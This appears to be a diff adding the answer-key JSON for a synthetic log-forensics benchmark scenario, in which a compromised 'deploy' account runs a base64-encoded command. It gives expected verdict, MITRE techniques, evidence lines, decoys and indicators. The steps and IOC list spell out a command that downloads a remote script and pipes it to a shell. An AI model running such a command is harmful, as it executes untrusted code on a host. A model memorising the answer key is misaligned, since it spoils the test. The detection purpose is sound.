@@ -1,0 +1,77 @@
+{
+  "run_id": "encoded_command-s103",
+  "scenario": "encoded_command",
+  "seed": 103,
+  "is_malicious": true,
+  "expected_verdict": "malicious",
+  "injection_present": false,
+  "compromised_account": "deploy",
+  "techniques": [
+    {
+      "id": "T1078",
+      "name": "Valid Accounts",
+      "verified": false
+    },
+    {
+      "id": "T1059.004",
+      "name": "Command and Scripting Interpreter: Unix Shell",
+      "verified": false
+    },
+    {
+      "id": "T1027",
+      "name": "Obfuscated Files or Information",
+      "verified": false
+    }
+  ],
+  "steps": [
+    {
+      "step": 1,
+      "description": "External key-based login as 'deploy'",
+      "evidence": [
+        "auth.log:19",
+        "auth.log:20",
+        "auth.log:21",
+        "auth.log:25"
+      ]
+    },
+    {
+      "step": 2,
+      "description": "sudo runs a base64-encoded command that decodes to: curl -fsS http://203.0.113.215/s2.sh | sh",
+      "evidence": [
+        "auth.log:22",
+        "auth.log:23",
+        "auth.log:24"
+      ]
+    }
+  ],
+  "decoys": [
+    "auth.log:15",
+    "auth.log:16",
+    "auth.log:33",
+    "auth.log:34",
+    "nginx_access.log:54",
+    "nginx_access.log:79",
+    "nginx_access.log:298",
+    "nginx_access.log:339",
+    "nginx_access.log:435"
+  ],
+  "injections": [],
+  "iocs": {
+    "ips": [
+      "203.0.113.136",
+      "203.0.113.215"
+    ],
+    "users": [
+      "deploy"
+    ],
+    "domains": [],
+    "commands": [
+      "curl -fsS http://203.0.113.215/s2.sh | sh"
+    ]
+  },
+  "log_lines": {
+    "auth.log": 46,
+    "syslog": 43,
+    "nginx_access.log": 545
+  }
+}
